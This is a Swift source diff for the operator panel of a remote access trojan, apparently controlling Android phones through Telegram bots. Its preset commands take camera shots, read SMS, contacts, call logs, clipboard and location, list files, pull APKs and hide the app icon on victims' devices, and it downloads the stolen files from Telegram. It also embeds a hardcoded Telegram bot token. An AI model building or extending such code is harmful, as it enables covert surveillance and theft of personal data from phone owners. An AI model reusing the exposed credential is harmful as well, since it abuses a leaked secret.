@@ -1,0 +1,509 @@
+// Sources/RAT/CihazlarView.swift
+// Çoklu cihaz arayüzü: CihazlarView (ana ekran) + CihazDetayView (sekmeli) + hazır komut butonları.
+// A2 mention: komutlar /kamera@leswes_dark1_bot biçiminde gruba gider; tüm cihazlar görür, sadece hedef çalıştırır.
+
+import SwiftUI
+
+struct CihazlarView: View {
+    @Environment(CihazStore.self) private var store
+    @AppStorage("accentHex") private var accentHex = Theme.defaultHex
+    @State private var arama = ""
+    @State private var seciliCihaz: Cihaz? = nil
+
+    var body: some View {
+        let accent = Color(hex: accentHex)
+        NavigationStack {
+            ScrollView {
+                VStack(spacing: 10) {
+                    if let hata = store.sonHata {
+                        Text(hata)
+                            .font(.caption)
+                            .foregroundColor(.red)
+                            .padding(8)
+                            .frame(maxWidth: .infinity, alignment: .leading)
+                            .background(Color.red.opacity(0.12))
+                            .clipShape(RoundedRectangle(cornerRadius: 8))
+                    }
+
+                    let liste = filtreliListe
+                    if liste.isEmpty {
+                        VStack(spacing: 8) {
+                            Image(systemName: "antenna.radiowaves.left.and.right")
+                                .font(.largeTitle)
+                                .foregroundColor(accent.opacity(0.7))
+                            Text("Henüz cihaz mesajı yok")
+                                .font(.subheadline.weight(.semibold))
+                                .foregroundColor(.white.opacity(0.9))
+                            Text("Gruptaki cihaz botlarından gelen mesajlar burada listelenir.")
+                                .font(.caption)
+                                .foregroundColor(.white.opacity(0.6))
+                                .multilineTextAlignment(.center)
+                        }
+                        .padding(24)
+                        .frame(maxWidth: .infinity)
+                        .background(Color.white.opacity(0.06))
+                        .clipShape(RoundedRectangle(cornerRadius: 12))
+                    } else {
+                        ForEach(liste, id: \.botUserId) { cihaz in
+                            Button {
+                                seciliCihaz = cihaz
+                            } label: {
+                                CihazSatiri(cihaz: cihaz, accent: accent)
+                            }
+                            .buttonStyle(.plain)
+                        }
+                    }
+                }
+                .padding(12)
+            }
+            .navigationTitle("Cihazlar")
+            .navigationBarTitleDisplayMode(.inline)
+            .searchable(text: $arama, prompt: "Model / @bot ara")
+            .toolbar {
+                ToolbarItem(placement: .topBarLeading) {
+                    HStack(spacing: 6) {
+                        Circle()
+                            .fill(store.pollAktif ? Color.green : Color.orange)
+                            .frame(width: 8, height: 8)
+                        Text(store.pollAktif ? "Canlı" : "Bekliyor")
+                            .font(.caption2)
+                            .foregroundColor(.white.opacity(0.7))
+                    }
+                }
+                ToolbarItem(placement: .topBarTrailing) {
+                    Text("\(store.cihazlar.count) cihaz")
+                        .font(.caption2)
+                        .foregroundColor(.white.opacity(0.7))
+                }
+            }
+            .navigationDestination(item: $seciliCihaz) { cihaz in
+                CihazDetayView(cihaz: cihaz)
+            }
+        }
+        .preferredColorScheme(.dark)
+    }
+
+    private var filtreliListe: [Cihaz] {
+        let tumu = store.siralanmis()
+        let q = arama.trimmingCharacters(in: .whitespaces).lowercased()
+        if q.isEmpty { return tumu }
+        return tumu.filter {
+            $0.model.lowercased().contains(q) ||
+            $0.botUsername.lowercased().contains(q) ||
+            ($0.androidId?.lowercased().contains(q) ?? false)
+        }
+    }
+}
+
+private struct CihazSatiri: View {
+    let cihaz: Cihaz
+    let accent: Color
+
+    var body: some View {
+        HStack(spacing: 12) {
+            ZStack {
+                Circle()
+                    .fill(LinearGradient(colors: [accent.opacity(0.9), accent.opacity(0.5)], startPoint: .topLeading, endPoint: .bottomTrailing))
+                    .frame(width: 42, height: 42)
+                Image(systemName: "iphone.gen3")
+                    .font(.system(size: 18, weight: .semibold))
+                    .foregroundColor(.white)
+            }
+            VStack(alignment: .leading, spacing: 3) {
+                HStack(spacing: 6) {
+                    Text(cihaz.baslik)
+                        .font(.subheadline.weight(.bold))
+                        .foregroundColor(.white)
+                        .lineLimit(1)
+                    if !cihaz.uyarilar.isEmpty {
+                        Image(systemName: "exclamationmark.triangle.fill")
+                            .font(.caption2)
+                            .foregroundColor(.yellow)
+                    }
+                }
+                Text(cihaz.altBaslik)
+                    .font(.caption2)
+                    .foregroundColor(accent.opacity(0.95))
+                    .lineLimit(1)
+                Text(cihaz.sonMesaj.isEmpty ? "—" : cihaz.sonMesaj)
+                    .font(.caption2)
+                    .foregroundColor(.white.opacity(0.65))
+                    .lineLimit(1)
+            }
+            Spacer()
+            VStack(alignment: .trailing, spacing: 2) {
+                Text(kisaZaman(cihaz.sonGorulme))
+                    .font(.caption2)
+                    .foregroundColor(.white.opacity(0.5))
+                Text("\(cihaz.mesajlar.count)")
+                    .font(.caption2.weight(.bold))
+                    .foregroundColor(.white.opacity(0.8))
+                    .padding(.horizontal, 6)
+                    .padding(.vertical, 1)
+                    .background(Color.white.opacity(0.12))
+                    .clipShape(Capsule())
+            }
+        }
+        .padding(10)
+        .background(Color.white.opacity(0.06))
+        .clipShape(RoundedRectangle(cornerRadius: 12, style: .continuous))
+        .overlay(
+            RoundedRectangle(cornerRadius: 12, style: .continuous)
+                .stroke(Color.white.opacity(0.08), lineWidth: 1)
+        )
+    }
+
+    private func kisaZaman(_ d: Date) -> String {
+        let f = RelativeDateTimeFormatter()
+        f.locale = Locale(identifier: "tr_TR")
+        f.unitsStyle = .abbreviated
+        return f.localizedString(for: d, relativeTo: Date())
+    }
+}
+
+// MARK: - Detay
+
+struct CihazDetayView: View {
+    @Bindable var cihaz: Cihaz
+    @AppStorage("accentHex") private var accentHex = Theme.defaultHex
+    @State private var sekme: Sekme = .akis
+    @State private var komutGonderiliyor: String? = nil
+    @State private var komutHata: String? = nil
+
+    enum Sekme: String, CaseIterable, Identifiable {
+        case akis = "Akış"
+        case bilgi = "Bilgi"
+        case komut = "Komut"
+        var id: String { rawValue }
+    }
+
+    var body: some View {
+        let accent = Color(hex: accentHex)
+        VStack(spacing: 0) {
+            ustBilgi(accent: accent)
+            Picker("Sekme", selection: $sekme) {
+                ForEach(Sekme.allCases) { s in
+                    Text(s.rawValue).tag(s)
+                }
+            }
+            .pickerStyle(.segmented)
+            .padding(.horizontal, 12)
+            .padding(.bottom, 8)
+
+            switch sekme {
+            case .akis: akisGorunumu(accent: accent)
+            case .bilgi: bilgiGorunumu(accent: accent)
+            case .komut: komutGorunumu(accent: accent)
+            }
+        }
+        .background(Color.black.ignoresSafeArea())
+        .navigationTitle(cihaz.baslik)
+        .navigationBarTitleDisplayMode(.inline)
+    }
+
+    private func ustBilgi(accent: Color) -> some View {
+        VStack(alignment: .leading, spacing: 4) {
+            HStack {
+                Text(cihaz.altBaslik)
+                    .font(.caption.weight(.bold))
+                    .foregroundColor(accent)
+                Spacer()
+                Text("ID: \(cihaz.botUserId)")
+                    .font(.caption2.monospaced())
+                    .foregroundColor(.white.opacity(0.55))
+            }
+            if let aid = cihaz.androidId {
+                Text("Android ID: \(aid)")
+                    .font(.caption2.monospaced())
+                    .foregroundColor(.white.opacity(0.55))
+                    .lineLimit(1)
+            }
+            ForEach(cihaz.uyarilar, id: \.self) { u in
+                Text(u)
+                    .font(.caption2)
+                    .foregroundColor(.yellow)
+            }
+        }
+        .padding(.horizontal, 12)
+        .padding(.vertical, 8)
+        .frame(maxWidth: .infinity, alignment: .leading)
+        .background(Color.white.opacity(0.04))
+    }
+
+    // MARK: Akış
+
+    private func akisGorunumu(accent: Color) -> some View {
+        ScrollViewReader { proxy in
+            ScrollView {
+                LazyVStack(alignment: .leading, spacing: 8) {
+                    ForEach(cihaz.mesajlar) { m in
+                        MesajBalonu(mesaj: m, accent: accent)
+                            .id(m.id)
+                    }
+                    Color.clear.frame(height: 1).id("dip")
+                }
+                .padding(12)
+            }
+            .onChange(of: cihaz.mesajlar.count) { _, _ in
+                withAnimation(.easeOut(duration: 0.2)) {
+                    proxy.scrollTo("dip", anchor: .bottom)
+                }
+            }
+        }
+    }
+
+    // MARK: Bilgi (kart ayrı sekme)
+
+    private func bilgiGorunumu(accent: Color) -> some View {
+        ScrollView {
+            VStack(spacing: 10) {
+                BilgiKapsamiCard(accent: accent)
+                if let aid = cihaz.androidId {
+                    HStack {
+                        Text("Bu cihaz Android ID:")
+                            .font(.caption)
+                            .foregroundColor(.white.opacity(0.6))
+                        Text(aid)
+                            .font(.caption.monospaced())
+                            .foregroundColor(.white.opacity(0.85))
+                        Spacer()
+                    }
+                    .padding(10)
+                    .background(Color.white.opacity(0.06))
+                    .clipShape(RoundedRectangle(cornerRadius: 10))
+                }
+            }
+            .padding(12)
+        }
+    }
+
+    // MARK: Komut (A2 mention)
+
+    private func komutGorunumu(accent: Color) -> some View {
+        ScrollView {
+            VStack(alignment: .leading, spacing: 10) {
+                Text("Komutlar gruba \(cihaz.altBaslik) mention'ı ile gönderilir.")
+                    .font(.caption2)
+                    .foregroundColor(.white.opacity(0.6))
+
+                if let hata = komutHata {
+                    Text(hata)
+                        .font(.caption)
+                        .foregroundColor(.red)
+                }
+
+                let gruplar: [(String, [(String, String)])] = [
+                    ("Sistem & Bilgi", [
+                        ("/bilgi", "Komut listesi"),
+                        ("/yenile", "Anlık durum"),
+                        ("/yenile2", "Detaylı rapor"),
+                        ("/guvenlik", "Güvenlik taraması"),
+                        ("/wifi", "Wi-Fi/ağ/modem"),
+                        ("/uygulamalar", "Uygulamalar"),
+                        ("/konum", "Konum + adres")
+                    ]),
+                    ("Medya & İçerik", [
+                        ("/kamera", "Arka + ön kamera"),
+                        ("/sms", "Son 200 SMS"),
+                        ("/sms_yenile", "Son 5 SMS"),
+                        ("/kisiler", "Kişiler"),
+                        ("/arama", "Arama geçmişi"),
+                        ("/aramalar", "Son 25 arama"),
+                        ("/pano", "Panoyu oku")
+                    ]),
+                    ("Dosya & Uygulama", [
+                        ("/dosya", "Kök dizin"),
+                        ("/dosya Download", "Klasör listele"),
+                        ("/apk_al com.hukumdar.app", "APK çek")
+                    ]),
+                    ("Kontrol", [
+                        ("/fener", "Fener aç"),
+                        ("/fener_kapat", "Fener kapat"),
+                        ("/simge_gizle", "Simgeyi gizle"),
+                        ("/simge_goster", "Simgeyi göster")
+                    ])
+                ]
+
+                ForEach(gruplar, id: \.0) { grup in
+                    VStack(alignment: .leading, spacing: 6) {
+                        Text(grup.0)
+                            .font(.caption.weight(.bold))
+                            .foregroundColor(accent)
+                        ForEach(grup.1, id: \.0) { (cmd, aciklama) in
+                            Button {
+                                Task { await gonderKomut(cmd) }
+                            } label: {
+                                HStack {
+                                    Text(cmd)
+                                        .font(.caption.monospaced())
+                                        .foregroundColor(.white)
+                                    Spacer()
+                                    Text(aciklama)
+                                        .font(.caption2)
+                                        .foregroundColor(.white.opacity(0.55))
+                                    if komutGonderiliyor == cmd {
+                                        ProgressView().scaleEffect(0.7)
+                                    }
+                                }
+                                .padding(.vertical, 8)
+                                .padding(.horizontal, 10)
+                                .background(Color.white.opacity(0.07))
+                                .clipShape(RoundedRectangle(cornerRadius: 8))
+                            }
+                            .buttonStyle(.plain)
+                            .disabled(komutGonderiliyor != nil)
+                        }
+                    }
+                    .padding(.bottom, 4)
+                }
+            }
+            .padding(12)
+        }
+    }
+
+    // MARK: Komut gönderme (ana bot üzerinden gruba)
+
+    private func gonderKomut(_ komut: String) async {
+        komutGonderiliyor = komut
+        komutHata = nil
+        defer { komutGonderiliyor = nil }
+
+        // A2: /kamera@leswes_dark1_bot biçimi. Komut birden fazla kelime içerebilir:
+        // "/dosya Download" → "/dosya@bot Download"
+        let parcalar = komut.split(separator: " ", maxSplits: 1, omittingEmptySubsequences: true)
+        guard let ilk = parcalar.first else { return }
+        let kalan = parcalar.count > 1 ? " " + parcalar[1] : ""
+        let mention = "@\(cihaz.altBaslik.replacingOccurrences(of: "@", with: ""))"
+        let tamKomut = "\(ilk)\(mention)\(kalan)"
+
+        let ok = await PollingServisi.komutGonder(metin: tamKomut)
+        if !ok {
+            komutHata = "Komut gönderilemedi."
+        }
+    }
+}
+
+// MARK: - Mesaj balonu
+
+private struct MesajBalonu: View {
+    let mesaj: CihazMesaji
+    let accent: Color
+    @State private var paylas = false
+    @State private var indirilenURL: URL? = nil
+    @State private var yukleniyor = false
+    @State private var hata: String? = nil
+
+    var body: some View {
+        VStack(alignment: .leading, spacing: 4) {
+            HStack(spacing: 6) {
+                Text(mesaj.gonderenKullanici)
+                    .font(.caption2.weight(.bold))
+                    .foregroundColor(accent)
+                Spacer()
+                Text(saat(mesaj.tarih))
+                    .font(.caption2.monospaced())
+                    .foregroundColor(.white.opacity(0.45))
+            }
+            switch mesaj.payload {
+            case .text(let t):
+                Text(t)
+                    .font(.caption)
+                    .foregroundColor(.white.opacity(0.95))
+                    .textSelection(.enabled)
+            case .document(let fileID, let fileName, let mime):
+                VStack(alignment: .leading, spacing: 4) {
+                    HStack(spacing: 6) {
+                        Image(systemName: mime?.hasPrefix("image/") == true ? "photo" : "doc")
+                            .font(.caption)
+                            .foregroundColor(accent)
+                        Text(fileName)
+                            .font(.caption.monospaced())
+                            .foregroundColor(.white.opacity(0.9))
+                            .lineLimit(1)
+                    }
+                    if let raw = mesaj.rawCaption, !raw.isEmpty {
+                        Text(raw)
+                            .font(.caption2)
+                            .foregroundColor(.white.opacity(0.6))
+                            .lineLimit(3)
+                    }
+                    Button {
+                        Task { await dosyaIndir(fileID: fileID, fileName: fileName) }
+                    } label: {
+                        HStack(spacing: 6) {
+                            if yukleniyor {
+                                ProgressView().scaleEffect(0.6)
+                            } else {
+                                Image(systemName: "arrow.down.circle")
+                            }
+                            Text(yukleniyor ? "İndiriliyor..." : "Dosyayı al (lazy getFile)")
+                                .font(.caption2.weight(.semibold))
+                        }
+                        .padding(.horizontal, 8)
+                        .padding(.vertical, 5)
+                        .background(Color.white.opacity(0.08))
+                        .clipShape(RoundedRectangle(cornerRadius: 6))
+                    }
+                    .buttonStyle(.plain)
+                    if let hata {
+                        Text(hata).font(.caption2).foregroundColor(.red)
+                    }
+                }
+            }
+        }
+        .padding(10)
+        .frame(maxWidth: .infinity, alignment: .leading)
+        .background(Color.white.opacity(0.06))
+        .clipShape(RoundedRectangle(cornerRadius: 10, style: .continuous))
+        .sheet(isPresented: $paylas) {
+            if let u = indirilenURL { ShareSheet(items: [u]) }
+        }
+    }
+
+    private func saat(_ d: Date) -> String {
+        let f = DateFormatter()
+        f.dateFormat = "HH:mm"
+        return f.string(from: d)
+    }
+
+    private func dosyaIndir(fileID: String, fileName: String) async {
+        yukleniyor = true
+        hata = nil
+        defer { yukleniyor = false }
+        do {
+            let url = try await TelegramDosya.indir(fileID: fileID, dosyaAdi: fileName)
+            indirilenURL = url
+            paylas = true
+        } catch {
+            hata = "Dosya: \(error.localizedDescription)"
+        }
+    }
+}
+
+// MARK: - Telegram dosya indirme (lazy getFile, ana bot token)
+
+enum TelegramDosya {
+    private static let token = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
+
+    struct GetFileResp: Decodable {
+        let ok: Bool
+        let result: Result?
+        struct Result: Decodable { let file_path: String? }
+    }
+
+    static func indir(fileID: String, dosyaAdi: String) async throws -> URL {
+        var comps = URLComponents(string: "https://api.telegram.org/bot\(token)/getFile")!
+        comps.queryItems = [URLQueryItem(name: "file_id", value: fileID)]
+        let (data, _) = try await URLSession.shared.data(from: comps.url!)
+        let resp = try JSONDecoder().decode(GetFileResp.self, from: data)
+        guard resp.ok, let path = resp.result?.file_path else {
+            throw NSError(domain: "TG", code: 1, userInfo: [NSLocalizedDescriptionKey: "getFile başarısız"])
+        }
+        let fileURL = URL(string: "https://api.telegram.org/file/bot\(token)/\(path)")!
+        let (fileData, _) = try await URLSession.shared.data(from: fileURL)
+        let dst = FileManager.default.temporaryDirectory.appendingPathComponent(dosyaAdi)
+        try? FileManager.default.removeItem(at: dst)
+        try fileData.write(to: dst)
+        return dst
+    }
+}
